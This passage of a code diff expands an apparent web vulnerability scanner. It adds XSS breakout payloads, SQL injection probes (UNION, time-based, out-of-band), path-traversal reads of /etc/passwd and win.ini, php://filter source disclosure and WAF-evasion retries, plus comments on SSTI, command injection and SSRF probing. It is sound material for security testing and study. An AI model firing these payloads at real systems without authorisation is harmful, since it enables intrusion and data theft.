+                 "<svg/onload=alert(1)><!--")
+
+
+def _xss_js_enclosing_quote(seg: str) -> str:
+    """Scan a <script>-block substring up to the reflection point and return the currently-OPEN
+    JS string delimiter (' " or `), or '' if the reflection sits in bare JS code. Respects
+    backslash escapes and // and /* */ comments so a quote inside a comment isn't mistaken for an
+    open string."""
+    q = ""
+    k = 0
+    n = len(seg)
+    while k < n:
+        c = seg[k]
+        if q:
+            if c == "\\":
+                k += 2
+                continue
+            if c == q:
+                q = ""
+        else:
+            if c in ("'", '"', "`"):
+                q = c
+            elif c == "/" and k + 1 < n and seg[k + 1] == "/":
+                nl = seg.find("\n", k)
+                if nl < 0:
+                    break
+                k = nl
+                continue
+            elif c == "/" and k + 1 < n and seg[k + 1] == "*":
+                en = seg.find("*/", k)
+                if en < 0:
+                    break
+                k = en + 1
+        k += 1
+    return q
+
+
+def _xss_attr_quote(tag: str) -> str:
+    """Given the open-tag substring up to the reflection point, return the OPEN attribute-value
+    quote (' or "), or '' when the value is unquoted (or we are in attribute-name position — an
+    unquoted `>` breakout still closes the tag there)."""
+    q = ""
+    for c in tag:
+        if q:
+            if c == q:
+                q = ""
+        elif c in ('"', "'"):
+            q = c
+    return q
+
+
+def _xss_classify(body: str, i: int) -> dict:
+    """Classify the syntactic context of a reflection at index `i`. Returns a dict with keys:
+      ctx   : 'script' | 'css' | 'comment' | 'attr' | 'text'
+      quote : for 'script' the open JS-string delimiter; for 'attr' the open attr-value quote; else ''
+      tag   : (attr only) enclosing tag name
+      attr  : (attr only) current attribute name
+      uri   : (attr only) True when the attribute carries a URI (href/src/...)."""
+    pre = body[:i]
+    low = pre.lower()
+    so = low.rfind("<script")
+    sc = low.rfind("</script")
+    if so > sc and so >= 0:
+        return {"ctx": "script", "quote": _xss_js_enclosing_quote(body[so:i])}
+    yo = low.rfind("<style")
+    yc = low.rfind("</style")
+    if yo > yc and yo >= 0:
+        return {"ctx": "css", "quote": ""}
+    co = low.rfind("<!--")
+    cc = low.rfind("-->")
+    if co > cc and co >= 0:
+        return {"ctx": "comment", "quote": ""}
+    lt = pre.rfind("<")
+    gt = pre.rfind(">")
+    if lt > gt and lt >= 0:
+        tag = body[lt:i]
+        mtn = _XSS_TAGNAME_RE.match(tag)
+        if mtn and not mtn.group(1):          # a start tag (not </...>): attribute region
+            tagname = mtn.group(2).lower()
+            quote = _xss_attr_quote(tag)
+            attrname = ""
+            ma = _XSS_ATTRNAME_RE.search(tag)
+            if ma:
+                attrname = ma.group(1).lower()
+            uri = attrname in _XSS_URI_ATTRS
+            return {"ctx": "attr", "quote": quote, "tag": tagname, "attr": attrname, "uri": uri}
+    return {"ctx": "text", "quote": ""}
+
+
+def _xss_vectors(ctx: str, quote: str, cx: dict) -> list:
+    """Context-specific breakout vectors: (technique, payload, head, mode).
+      mode 'after'   : payload is APPENDED after the canary; `head` is the literal structural prefix
+                       that must survive VERBATIM right after the canary to confirm the breakout.
+      mode 'replace' : payload REPLACES the value (canary spliced via \\x00M\\x00); `head` is a
+                       compiled regex that must match the response to confirm."""
+    svg = "<svg onload=alert(1)>"
+    img = "<img src=x onerror=alert(1)>"
+    out = []
+    if ctx == "text":
+        out.append(("html-text/svg", svg, "<svg", "after"))
+        out.append(("html-text/img", img, "<img", "after"))
+    elif ctx == "comment":
+        out.append(("comment-breakout-bang", "--!>" + svg, "--!><svg", "after"))
+        out.append(("comment-breakout", "-->" + svg, "--><svg", "after"))
+    elif ctx == "css":
+        out.append(("style-breakout", "</style>" + svg, "</style><svg", "after"))
+    elif ctx == "script":
+        if quote == '"':
+            out.append(("js-dq-string-breakout", '";alert(1)//', '";', "after"))
+        elif quote == "'":
+            out.append(("js-sq-string-breakout", "';alert(1)//", "';", "after"))
+        elif quote == "`":
+            out.append(("js-template-breakout", "${alert(1)}", "${", "after"))
+        else:
+            out.append(("js-statement-breakout", ";alert(1)//", ";alert", "after"))
+        # Universal: the HTML parser closes <script> even inside a JS string/comment.
+        out.append(("script-tag-breakout", "</script>" + svg, "</script><svg", "after"))
+    elif ctx == "attr":
+        if quote == '"':
+            out.append(("attr-dq-tag-breakout", '"><svg onload=alert(1)>', '"><svg', "after"))
+            out.append(("attr-dq-handler", '" onmouseover="alert(1)', '" onmouseover=', "after"))
+        elif quote == "'":
+            out.append(("attr-sq-tag-breakout", "'><svg onload=alert(1)>", "'><svg", "after"))
+            out.append(("attr-sq-handler", "' onmouseover='alert(1)", "' onmouseover=", "after"))
+        else:
+            out.append(("attr-unq-tag-breakout", "><svg onload=alert(1)>", "><svg", "after"))
+            out.append(("attr-unq-handler", " onmouseover=alert(1) x=", " onmouseover=", "after"))
+        if cx.get("uri"):
+            out.append(("uri-javascript-scheme", "javascript:alert(1)//\x00M\x00",
+                        _XSS_JS_URI_RE, "replace"))
+    return out
+
+
+# ── LFI / path-traversal — maximally comprehensive payload matrices & oracles ──
+# Place at module scope (added right after the existing _LFI_PROBES block, ~line 1005).
+
+
+#            label            up-token    one-slash  pre_encoded
+
+_LFI_RCE_A, _LFI_RCE_B = 7919, 6553
+
+
+# ── SSTI (deep, multi-engine) ────────────────────────────────────────────────
+# Detection oracle: the engine evaluates arithmetic whose PRODUCT the literal payload never contains
+# (reflection cannot produce it), the product is ABSENT from the baseline page, and a 2nd DISTINCT
+# expression (different random factors) reproduces the behaviour. RCE oracle: a command whose OUTPUT
+# cannot arise from reflection — `id` -> uid=NN(...), or `echo $((A+B))` whose SUM the literal (which
+# carries only the addends A and B) can never contain.
+
+
+# Math-evaluation syntaxes, one per engine family. `AAA`/`BBB` are factor sentinels (chosen so they
+# never collide with the template sigils `{{ }} ${ } #{ } %{ } @( ) [[ ]]`). Several engines share a
+# sigil (`${...}` = Freemarker/Mako/JSP-EL/Thymeleaf) — the label is the best-effort family; the
+# oracle (product present AND literal absent AND absent-from-baseline AND cross-verified) is the proof.
+
+# Per-engine RCE gadgets. `CMDCMD` is the command sentinel; CMDs are single-quote-free so they drop
+# cleanly into the double-quoted string positions below. Java engines (Freemarker/Velocity/Thymeleaf)
+# use OUTPUT-CAPTURING gadgets (Execute / Scanner) so the `id` oracle actually sees uid=...; PHP/Python/
+# Ruby gadgets run through a shell so BOTH `id` and `echo $((A+B))` fire.
+
+# Blind SSTI (no reflected output) — engine-driven out-of-band HTTP callback via `curl CBURL`.
+
+
+# ── OS command injection (comprehensive) — payload families + reflection-proof oracles ────────
+# `id` execution signature: `uid=NN(name) gid=NN(` is produced ONLY by actually running `id`; the
+# `;id` payload contains no such text, so a match (absent from the base page) proves execution.
+# Every separator / wrapper that starts (or command-substitutes) a second command — unix + windows.
+
+# Time-based blind pairs: (control≈0s, slow≈5s, label). The control cancels the endpoint's own
+# latency so only the INJECTED sleep remains in the differential; ping -c/-n provides a ~5s delay
+# on hosts that lack /bin/sleep (busybox) or on Windows (ping -n 6 ≈ 5s of inter-echo waits).
+
+
+# ── SSRF payload corpus & confirmation oracles ───────────────────────────────
+# Insert this block at module scope immediately BEFORE `class ActiveAuditor:` (right after the
+# _NON_ID_NUMERIC frozenset). It must come AFTER _XXE_FILE_RE (which it reuses) and after _url/re are
+# imported — both hold at that location.
+
+
+# Per-provider cloud-metadata signatures. Each matches tokens that ONLY appear in a real metadata
+# response — or the metadata service's own "missing required header" error, which equally proves the
+# server-side fetch reached the link-local endpoint (GCP/Azure reject header-less requests with a
+# distinctive error rather than data).
+
+# (provider, path-after-host, signature, host). Hosts that are IPv4 literals get the full encoding
+# matrix from _ssrf_ip_reps(); hostnames (metadata.google.internal) are used verbatim.
+
+# Internal-service banner signatures — a match ABSENT from the baseline and surviving reflection-strip
+# means the server opened an internal socket and handed us the back-end's response.
+
+# host:port pairs probed over the fetcher — curated, bounded set across IPv4 loopback and IPv6 [::1].
+
+# Protocol-smuggling probes: (label, payload, signature). file:// is confirmed by local-file contents
+# (_XXE_FILE_RE, reused — defined above), dict:// & gopher:// by an internal-service banner.
 
 class ActiveAuditor:
     """Send crafted payloads to each insertion point and CONFIRM vulnerabilities by evidence:
@@ -1203,22 +1871,32 @@ class ActiveAuditor:
             pass
         return False
 
-    # -- SQL injection: error → boolean → time -------------------------------
+    # -- SQL injection: error → status → quote-diff → UNION → boolean → stacked/time → auth → OOB ----
+    # -- SQL injection: error → status → quote-diff → UNION → boolean → stacked/time → auth → OOB ----
     async def _sqli(self, ip: InsertionPoint, base: Response) -> list[WebFinding]:
+        """MAXIMALLY COMPREHENSIVE SQLi: every technique family gets a REAL probe and a
+        reflection-proof oracle. Families, in confirmation-strength order (first confirmed wins; the
+        audit() dedup collapses to one finding per param, so we TRY many paths to maximise detection):
+          error-based (all DBMS + extractvalue/CONVERT/CAST extraction), status-differential,
+          quote-differential, UNION-based (column-count discovery + DB-COMPUTED reflected value),
+          boolean-based blind (numeric/quote/paren, AND, confirmed with a 2nd constant pair),
+          time-based blind (MySQL/PG/MSSQL/Oracle, statistical + proportional re-confirm; the stacked
+          templates double as stacked-query proof), OR-based auth-bypass (login points only),
+          and OOB/DNS exfil (registered for later correlation when self.oob is wired)."""
         base_has_err = bool(_SQL_ERRORS.search(base.text))
         base_sig = _volatile_stripped_len(base.text)
-        # error-based — reuse the single-quote probe for the quote-differential below. WAF-evasive:
-        # a blocked quote is retried with %27/%2527/&#x27;/… so a WAF that filters a bare quote is
-        # bypassed instead of hiding the injection.
+        # ---- error-based: syntax breakers + DBMS error-extraction payloads --------------------------
+        # WAF-evasive: a blocked quote is retried with %27/%2527/&#x27;/… so a WAF that filters a bare
+        # quote cannot hide the injection. A NEW DB error absent from the baseline is reflection-proof
+        # (the literal payload never contains the error text). r_quote is reused by the diffs below.
         r_quote = await self._send_evasive(ip, "'")
-        for r, ch in [(r_quote, "'")] + [(None, c) for c in ("\"", "')", "\\")]:
-            if r is None:
-                r = await self._send_evasive(ip, ch)
+        for suf, label in _SQL_ERR_PROBES:
+            r = r_quote if suf == "'" else await self._send_evasive(ip, suf)
             if r.status and _SQL_ERRORS.search(r.text) and not base_has_err:
                 m = _SQL_ERRORS.search(r.text)
                 return [WebFinding("sqli", "high", ip.base.url, ip.name,
-                        f"error-based: appending {ch!r} produced a DB error: '{m.group(0)[:90]}'.",
-                        "error-based", 0.9, verified=True)]
+                        f"error-based ({label}): appending {suf!r} produced a DB error: "
+                        f"'{m.group(0)[:90]}'.", "error-based", 0.9, verified=True)]
         # status-transition — a lone quote that flips a 2xx baseline to a 5xx server error, reverted
         # by a balanced '', is a broken SQL query surfacing as HTTP 500. MANY real stacks (IIS/ASP
         # custom errors, hardened apps) return a GENERIC 500 with NO SQL text and NO usable size-diff,
@@ -1255,6 +1933,34 @@ class ActiveAuditor:
                             f"(sig {base_sig}->{qsig}) and a balanced '' restored it (sig "
                             f"{_volatile_stripped_len(rb.text)}) — SQL injection confirmed.",
                             "quote-diff", 0.85, verified=True)]
+        # ---- UNION-based: column-count discovery + DB-COMPUTED reflected value -----------------------
+        # Oracle discipline: the data column carries an ARITHMETIC expression `a*b`; the DB computes the
+        # PRODUCT, which the literal payload never contains. Seeing the product in the response (and NOT
+        # in the baseline, and NOT merely our echoed expression) proves the UNION executed — reflection
+        # alone can never trigger it. The product is placed in every column, so whichever column is
+        # string-typed surfaces it; we sweep the column count to find the valid arity.
+        if base.status and ip.kind in self.HEAVY_KINDS and not self._blocked(r_quote):
+            a, b = _random.randint(10000, 99999), _random.randint(10000, 99999)
+            prod, expr = str(a * b), f"{a}*{b}"
+            if prod not in (base.text or ""):          # guard: product must be NEW, not a page constant
+                for ctx_name, tmpl in _UNION_CTX:
+                    for n in range(1, _MAX_UNION_COLS + 1):
+                        cols = ",".join([expr] * n)
+                        suffix = tmpl.format(cols=cols)
+                        r = await self._send_evasive(ip, suffix)
+                        if not r.status or self._blocked(r):
+                            continue
+                        # reflection-proof: the COMPUTED product appears, it was absent from base, and
+                        # it is not just our literal `a*b` being echoed back verbatim.
+                        if prod in (r.text or "") and prod not in (base.text or ""):
+                            cnt_expr = (r.text or "").count(expr)
+                            cnt_prod = (r.text or "").count(prod)
+                            if cnt_prod > cnt_expr:
+                                return [WebFinding("sqli", "critical", ip.base.url, ip.name,
+                                        f"UNION-based ({ctx_name}, {n} columns): injected "
+                                        f"`UNION SELECT {expr}` and the DB-computed product {prod} was "
+                                        f"returned in a result column — full data-read SQL injection.",
+                                        "union-based", 0.95, verified=True)]
         # boolean-based (numeric + string contexts)
         if base.status and ip.kind in self.HEAVY_KINDS:
             def _bool_hit(rt, rf, t_suf, f_suf, tech):
@@ -1365,57 +2071,203 @@ class ActiveAuditor:
                                 f"possible auth-bypass SQLi: `{byp}` in '{ip.name}' changed the login "
                                 f"response size (sig {b1}->{ysig}, reproduced {y2}) vs a bad login — "
                                 f"needs a real login to confirm.", "login-bypass", 0.5, verified=False)]
-        # time-based (control vs 5s sleep, confirmed twice)
+        # ---- time-based blind (statistical + proportional re-confirm) --------------------------------
+        # Multi-DBMS (MySQL/PG/MSSQL/Oracle) across string/numeric/paren/stacked contexts. For each
+        # template: its own d=0 instance is the control (isolating the sleep from query-shape overhead),
+        # a d=5 instance must add a clear delay, and a d=2 re-confirm must show the delay SCALE DOWN with
+        # the requested seconds — network jitter does not scale with {d}, so this rejects it. The stacked
+        # templates double as the stacked-query oracle.
         if self.time_checks and ip.kind in self.HEAVY_KINDS and base.elapsed_ms < 3000:
-            for ctrl_p, slow_p in zip(_SQL_SLEEP["ctrl"], _SQL_SLEEP["slow"]):
-                c = await self.client.send(ip.mutate(ip.original + ctrl_p))
-                s = await self.client.send(ip.mutate(ip.original + slow_p))
-                if s.elapsed_ms - c.elapsed_ms >= 3800:
-                    s2 = await self.client.send(ip.mutate(ip.original + slow_p))
-                    if s2.elapsed_ms - c.elapsed_ms >= 3800:
-                        return [WebFinding("sqli", "high", ip.base.url, ip.name,
-                                f"time-based: {slow_p} delayed the response "
-                                f"{s.elapsed_ms - c.elapsed_ms:.0f}ms over control (confirmed 2x).",
-                                "time-based", 0.85, verified=True)]
+            D, D2 = 5, 2
+            for dbms, ctx, tmpl in _SQL_TIME_TMPL:
+                rnd, key = _random.randint(1000, 9999), self._canary()
+                def _p(d):
+                    return tmpl.format(o=ip.original, d=d, r=rnd, k=key)
+                ctrl = await self.client.send(ip.mutate(_p(0)))
+                if not ctrl.status or self._blocked(ctrl):
+                    continue
+                ctrl_ms = min(ctrl.elapsed_ms, base.elapsed_ms)   # tightest control baseline
+                slow = await self.client.send(ip.mutate(_p(D)))
+                big = slow.elapsed_ms - ctrl_ms
+                # require most of the requested 5s AND an absolute floor to clear sub-second jitter
+                if not (slow.status and big >= D * 1000 * 0.6 and big >= 3000):
+                    continue
+                slow2 = await self.client.send(ip.mutate(_p(D2)))   # proportional re-confirm
+                small = slow2.elapsed_ms - ctrl_ms
+                # the 2s probe must delay clearly LESS than the 5s probe, by ~ (D-D2)s, and still be a
+                # real delay itself — only a genuine server-side sleep scales this way.
+                if (slow2.status and small >= D2 * 1000 * 0.5
+                        and (big - small) >= (D - D2) * 1000 * 0.5):
+                    tech = "stacked-queries" if ctx == "stacked" else "time-based"
+                    return [WebFinding("sqli", "high", ip.base.url, ip.name,
+                            f"{tech} ({dbms}/{ctx}): a {D}s sleep delayed the response {big:.0f}ms over "
+                            f"control while a {D2}s sleep delayed only {small:.0f}ms — the delay scales "
+                            f"with the requested seconds (jitter-proof).", tech, 0.9, verified=True)]
+        # ---- OOB / DNS exfil (blind, correlated later) ----------------------------------------------
+        # When a Collaborator-like adapter is wired, fire DBMS-specific out-of-band callbacks (the only
+        # way to confirm fully-blind stacked SQLi with no in-band differential) and register the token;
+        # correlate_oast() checks for the hit after the scan. Guarded per the contract.
+        if (self.oob and hasattr(self.oob, "new_payload") and ip.kind in self.HEAVY_KINDS
+                and not self._blocked(r_quote)):
+            try:
+                token, cb = self.oob.new_payload()
+                host = cb.split("//", 1)[-1].strip("/").split("/")[0]
+                for _name, tmpl in _SQL_OOB_TMPL:
+                    await self.client.send(ip.mutate(ip.original + tmpl.format(o="", host=host)))
+                self._oast_pending.append((token, WebFinding(
+                    "sqli", "critical", ip.base.url, ip.name,
+                    f"out-of-band SQLi: a DBMS network callback to the collaborator was expected on "
+                    f"token {token} (blind/stacked SQL injection confirmed via OAST).",
+                    "oast", 0.95, verified=True)))
+            except Exception:
+                pass
         return []
 
-    # -- reflected XSS -------------------------------------------------------
     async def _xss(self, ip: InsertionPoint, base: Response) -> list[WebFinding]:
-        if ip.kind not in self.HEAVY_KINDS + ("header",):
+        """Reflected / DOM / context-aware XSS. Two-phase, low-FP + low-FN:
+        PHASE 1 reflects a CLEAN alnum canary (no structural chars) to locate every reflection and
+        classify its EXACT syntactic context (html-text, single/double/unquoted attribute, URI/href
+        attribute, inside <script> JS string '/"/`, bare JS statement, HTML comment, <style>/CSS).
+        PHASE 2 emits a context-SPECIFIC breakout per distinct context and CONFIRMS by an exact
+        raw-survival oracle: the structural breakout head (e.g. `"><svg`, `</script><svg`, `';`, `${`)
+        must appear LITERALLY immediately after the canary in the response, i.e. UNENCODED and not
+        backslash/entity-escaped. A multi-context polyglot is the fallback when context is ambiguous,
+        and canary-near-DOM-sink reflections inside <script> are flagged as potential DOM XSS."""
+        if ip.kind not in self.HEAVY_KINDS + ("header", "cookie"):
             return []
-        mark = self._canary()
-        # QUOTE-FREE probes. The old payload ended with `"'>`; on a param that is ALSO SQLi-vulnerable
-        # the single quote (') triggers a 500 SQL error, the canary never reflects, and reflected XSS
-        # is silently MISSED (confirmed live on testasp Search.asp/tfSearch: current->500/no-reflect,
-        # quote-free->200/reflected+unescaped). p1 packs svg AND img so a filter on one tag doesn't
-        # hide the other; p2 breaks out of an attribute value using a DOUBLE quote only (SQL string
-        # literals are single-quoted, so `"` does not trigger the SQL error that `'` does).
-        probes = (f"{mark}<svg/onload=1><img src=x onerror=1>", f'{mark}"><svg/onload=1>')
-        for payload in probes:
-            r = await self.client.send(ip.mutate(payload))
-            body = r.text or ""
-            if mark not in body:
-                continue
-            # The canary can reflect MULTIPLE times — URL-encoded in nav hrefs (safe: %253Csvg) AND raw
-            # in the page body (the actual XSS). body.find() would stop at the first (encoded) hit and
-            # miss the raw one, so scan EVERY occurrence and flag if the markup survives UNESCAPED at any.
-            start = 0
-            while True:
-                i = body.find(mark, start)
-                if i < 0:
-                    break
-                start = i + 1
-                near = body[i:i + 90]
-                if ("<svg" in near or "<img" in near) and "&lt;" not in near:
-                    ctx = self._xss_context(body, i)
-                    if ctx in ("html-text", "javascript", "attribute"):
-                        return [WebFinding("xss", "high", ip.base.url, ip.name,
-                                f"reflected UNENCODED in {ctx} context (canary {mark}, injected markup "
-                                f"survived). Confirm DOM execution with a browser.",
-                                f"reflected-{ctx}", 0.8, verified=(ctx == "html-text"))]
-        return []
+        # content-type gate: reflected markup only executes in HTML/XHTML/XML or script bodies —
+        # skip JSON/CSS/plain/images/fonts so a raw `<svg` echoed into a non-executable response
+        # is never mislabelled as XSS.
+        ct = ""
+        try:
+            ct = (base.headers or {}).get("content-type", "").lower()
+        except Exception:
+            ct = ""
+        if ct and not any(s in ct for s in ("html", "xhtml", "xml", "javascript", "ecmascript")):
+            return []
 
-    @staticmethod
+        mark = self._canary()
+        findings: list[WebFinding] = []
+
+        # ---- PHASE 1: clean canary -> find reflections + classify contexts ----
+        probeA = await self._send_evasive(ip, mark)
+        bodyA = probeA.text or ""
+        if mark not in bodyA:
+            return []
+
+        contexts = []
+        seen_sig = set()
+        pos = 0
+        while True:
+            i = bodyA.find(mark, pos)
+            if i < 0:
+                break
+            pos = i + 1
+            cx = _xss_classify(bodyA, i)
+            sig = (cx["ctx"], cx.get("quote", ""), bool(cx.get("uri", False)))
+            if sig not in seen_sig:
+                seen_sig.add(sig)
+                contexts.append((i, cx))
+            if len(contexts) >= 6:        # bound: distinct contexts are what matter, not every echo
+                break
+
+        # ---- DOM-sink reflection: canary lands inside a <script> next to a dangerous sink ----
+        for i, cx in contexts:
+            if cx["ctx"] == "script":
+                near = bodyA[max(0, i - 140):i + 140]
+                ms = _XSS_DOM_SINK_RE.search(near)
+                if ms:
+                    findings.append(WebFinding(
+                        "xss", "high", ip.base.url, ip.name,
+                        f"input reflected inside a <script> block adjacent to DOM sink "
+                        f"{ms.group(0)!r} (canary {mark}) - potential DOM-based XSS; confirm the "
+                        f"source-to-sink flow in a browser.",
+                        "dom-sink", 0.55, verified=False))
+                break
+
+        # ---- PHASE 2: per-context breakout confirmation (exact raw-survival oracle) ----
+        confirmed_keys = set()
+        for i, cx in contexts:
+            ctx = cx["ctx"]
+            quote = cx.get("quote", "")
+            key = (ctx, quote, bool(cx.get("uri", False)))
+            if key in confirmed_keys:
+                continue
+            survived = []
+            for tech, payload, head, mode in _xss_vectors(ctx, quote, cx):
+                try:
+                    if mode == "after":
+                        # append `mark + breakout`; the canary precedes the breakout, so the chars
+                        # right after the canary ARE our payload. Scan every reflection and require
+                        # the structural head to survive VERBATIM (encoding/escaping -> no match).
+                        r = await self._send_evasive(ip, mark + payload)
+                        b = r.text or ""
+                        hit = False
+                        jp = 0
+                        while True:
+                            j = b.find(mark, jp)
+                            if j < 0:
+                                break
+                            jp = j + 1
+                            seg = b[j + len(mark): j + len(mark) + len(head)]
+                            if seg == head:
+                                hit = True
+                                break
+                        if hit:
+                            survived.append(tech)
+                    elif mode == "replace":
+                        # URI/scheme vector: replace the whole value with a javascript: URI and confirm
+                        # it reflects raw inside an href/src-style attribute (scheme not encoded).
+                        val = payload.replace("\x00M\x00", mark)
+                        r = await self.client.send(ip.mutate(val))
+                        if self._blocked(r):
+                            continue
+                        b = r.text or ""
+                        if mark in b and head.search(b):
+                            survived.append(tech)
+                except Exception:
+                    continue
+            if survived:
+                confirmed_keys.add(key)
+                label = {
+                    "text": "HTML text",
+                    "attr": (((quote + "-quoted") if quote else "unquoted") + " attribute"
+                             + (" (URI/href)" if cx.get("uri") else "")),
+                    "script": "<script> " + (("JS " + quote + "-string") if quote else "JS statement"),
+                    "comment": "HTML comment",
+                    "css": "<style>/CSS",
+                }.get(ctx, ctx)
+                findings.append(WebFinding(
+                    "xss", "high", ip.base.url, ip.name,
+                    f"reflected XSS in {label} context (canary {mark}): breakout survived UNENCODED "
+                    f"via {', '.join(survived)}. Structural metacharacters reached the response intact "
+                    f"(entity/backslash escaping absent at the sink).",
+                    f"reflected-{ctx}", 0.95, verified=True))
+
+        # ---- POLYGLOT fallback: only if no context-specific reflected XSS was confirmed ----
+        if not any(getattr(f, "verified", False) and f.technique.startswith("reflected")
+                   for f in findings):
+            try:
+                r = await self._send_evasive(ip, mark + _XSS_POLYGLOT)
+                b = r.text or ""
+                j = b.find(mark)
+                if j >= 0:
+                    near = b[j: j + len(mark) + len(_XSS_POLYGLOT) + 24]
+                    low = near.lower()
+                    has_tag = ("<svg" in low) or ("<img" in low)
+                    has_handler = bool(re.search(r"onload=|onerror=|onclick=", near, re.I))
+                    escaped = ("&lt;" in near) or ("&#x3c;" in low) or ("&#60;" in near)
+                    if has_tag and has_handler and not escaped:
+                        findings.append(WebFinding(
+                            "xss", "high", ip.base.url, ip.name,
+                            f"reflected XSS: multi-context polyglot survived UNENCODED at canary {mark} "
+                            f"(executable tag + event handler intact; context boundary-agnostic).",
+                            "reflected-polyglot", 0.8, verified=True))
+            except Exception:
+                pass
+
+        return findings
+
     def _xss_context(body: str, i: int) -> str:
         pre = body[max(0, i - 120):i].lower()
         if pre.rfind("<script") > pre.rfind("</script"):
@@ -1428,60 +2280,481 @@ class ActiveAuditor:
 
     # -- LFI / path traversal ------------------------------------------------
     async def _lfi(self, ip: InsertionPoint, base: Response) -> list[WebFinding]:
+        """Local File Inclusion / path traversal — maximally comprehensive. Every technique family
+        below sends REAL probes and confirms with an EVIDENCE oracle (a file-content signature, a
+        base64-decoded secret, an executed command's output, a computed value, or an OAST callback),
+        never by reflection. Every oracle is gated 'NEW vs base' so a page that already shows the
+        signature (a tutorial / CTF hint) cannot produce a false positive. WAF-blocked probes are
+        retried with encoded mutations via the same path _send_evasive uses."""
         if ip.kind not in self.HEAVY_KINDS:
             return []
-        for payload, sig in _LFI_PROBES:
-            r = await self.client.send(ip.mutate(payload))
-            if r.status and sig.search(r.text) and not sig.search(base.text or ""):
+        btext = base.text or ""
+        passwd_in_base = bool(_LFI_PASSWD_RE.search(btext))
+        try:
+            from agenticscanner.core.payload_mutations import mutations_with_names as _mut
+        except Exception:
+            _mut = None
+
+        async def _fetch(value: str, pre_encoded: bool = False, append: bool = False,
+                         extra_headers: dict = None):
+            """Send `value` at this insertion point; retry WAF-blocked probes with encoded variants.
+            pre_encoded values are spliced RAW into the query so %2527/%c0%af survive unchanged."""
+            if pre_encoded and ip.kind == "query":
+                req = self._raw_query_req(ip, value)
+            else:
+                req = ip.mutate(value, mode="append" if append else "replace")
+            if extra_headers:
+                req.headers = {**(req.headers or {}), **extra_headers}
+            r = await self.client.send(req)
+            if self._blocked(r) and _mut is not None:
+                for _n, mvar in _mut(value):
+                    req2 = self._raw_query_req(ip, mvar) if ip.kind == "query" \
+                        else ip.mutate(mvar, mode="replace")
+                    if extra_headers:
+                        req2.headers = {**(req2.headers or {}), **extra_headers}
+                    r2 = await self.client.send(req2)
+                    if not self._blocked(r2):
+                        logger.info(f"[web_audit] LFI WAF-evasion '{_n}' bypassed block on "
+                                    f"{ip.name!r} @ {ip.base.url}")
+                        return r2
+            return r
+
+        async def _sweep(seps, build, oracle, in_base):
+            """Run the depth×encoding traversal matrix for one target/oracle; return (label,val,resp)
+            on the first NEW signature, else None."""
+            if in_base:
+                return None
+            for depth in _LFI_DEPTHS:
+                for label, up, slash, pre in seps:
+                    if pre and ip.kind != "query":
+                        continue            # pre-encoded only survives a raw query splice
+                    val = build(up, slash, depth)
+                    r = await _fetch(val, pre_encoded=pre)
+                    if r.status and oracle.search(r.text or "") and not oracle.search(btext):
+                        return (label, val, r)
+            return None
+
+        # 1) php://filter base64 — SOURCE DISCLOSURE + /etc/passwd (decode & verify)
+        for res in ("/etc/passwd", "../../../../../../../../etc/passwd"):
+            for tmpl in (f"php://filter/convert.base64-encode/resource={res}",
+                         f"php://filter/read=convert.base64-encode/resource={res}"):
+                r = await _fetch(tmpl)
+                if r.status:
+                    dec = _lfi_b64_find(r.text or "", _LFI_PASSWD_RE)
+                    if dec and not passwd_in_base:
+                        return [WebFinding("lfi", "high", ip.base.url, ip.name,
+                                f"php://filter base64 disclosed /etc/passwd (decoded: "
+                                f"{dec.strip().splitlines()[0][:80]!r}) — file read confirmed.",
+                                "php-filter-base64", 0.95, verified=True)]
+        if not _LFI_PHP_SRC_RE.search(btext):
+            cands = []
+            if ip.original and "/" not in str(ip.original) and "\\" not in str(ip.original):
+                cands += [str(ip.original), f"{ip.original}.php"]
+            cands += _lfi_source_candidates(ip.base.url)
+            seen = set()
+            for cand in cands:
+                if cand in seen:
+                    continue
+                seen.add(cand)
+                r = await _fetch(f"php://filter/convert.base64-encode/resource={cand}")
+                if r.status:
+                    dec = _lfi_b64_find(r.text or "", _LFI_PHP_SRC_RE)
+                    if dec:
+                        return [WebFinding("lfi", "high", ip.base.url, ip.name,
+                                f"php://filter base64 disclosed server-side source of {cand!r} "
+                                f"(decoded PHP tags present) — source-code disclosure.",
+                                "php-filter-source", 0.9, verified=True)]
+
+        # 2) traversal → /etc/passwd (depths × url/double-url/overlong/nested/null-byte)
+        hit = await _sweep(_LFI_NIX_SEPS,
+                           lambda up, slash, d: (up * d) + "etc" + slash + "passwd",
+                           _LFI_PASSWD_RE, passwd_in_base)
+        if hit:
+            label, val, r = hit
+            return [WebFinding("lfi", "high", ip.base.url, ip.name,
+                    f"path traversal ({label}) returned /etc/passwd for {val!r} — LFI confirmed.",
+                    "file-read", 0.95, verified=True)]
+        if not passwd_in_base:
+            for val in ("/etc/passwd", "file:///etc/passwd", "/etc/passwd%00"):
+                r = await _fetch(val, pre_encoded=("%00" in val) and ip.kind == "query")
+                if r.status and _LFI_PASSWD_RE.search(r.text or ""):
+                    return [WebFinding("lfi", "high", ip.base.url, ip.name,
+                            f"absolute file read {val!r} returned /etc/passwd — LFI confirmed.",
+                            "file-read", 0.95, verified=True)]
+        if not passwd_in_base and ip.kind == "query":
+            for up, slash in (("..%2f", "%2f"), ("../", "/")):
+                core = up * 8 + "etc" + slash + "passwd"
+                for suf in ("%00", "%00.php", "%00.html"):
+                    r = await _fetch(core + suf, pre_encoded=True)
+                    if r.status and _LFI_PASSWD_RE.search(r.text or ""):
+                        return [WebFinding("lfi", "high", ip.base.url, ip.name,
+                                f"null-byte truncation {core + suf!r} returned /etc/passwd — LFI confirmed.",
+                                "null-byte", 0.9, verified=True)]
+
+        # 3) Windows targets (win.ini / boot.ini)
+        winini_in_base = bool(_LFI_WIN_INI_RE.search(btext))
+        hit = await _sweep(_LFI_WIN_SEPS,
+                           lambda up, slash, d: (up * d) + "windows" + slash + "win.ini",
+                           _LFI_WIN_INI_RE, winini_in_base)
+        if hit:
+            label, val, r = hit
+            return [WebFinding("lfi", "high", ip.base.url, ip.name,
+                    f"path traversal ({label}) returned Windows win.ini for {val!r} — LFI confirmed.",
+                    "file-read", 0.95, verified=True)]
+        bootini_in_base = bool(_LFI_BOOT_INI_RE.search(btext))
+        hit = await _sweep(_LFI_WIN_SEPS,
+                           lambda up, slash, d: (up * d) + "boot.ini",
+                           _LFI_BOOT_INI_RE, bootini_in_base)
+        if hit:
+            label, val, r = hit
+            return [WebFinding("lfi", "high", ip.base.url, ip.name,
+                    f"path traversal ({label}) returned Windows boot.ini for {val!r} — LFI confirmed.",
+                    "file-read", 0.9, verified=True)]
+        if not winini_in_base:
+            for val in (r"C:\windows\win.ini", "C:/windows/win.ini", "file:///C:/windows/win.ini"):
+                r = await _fetch(val)
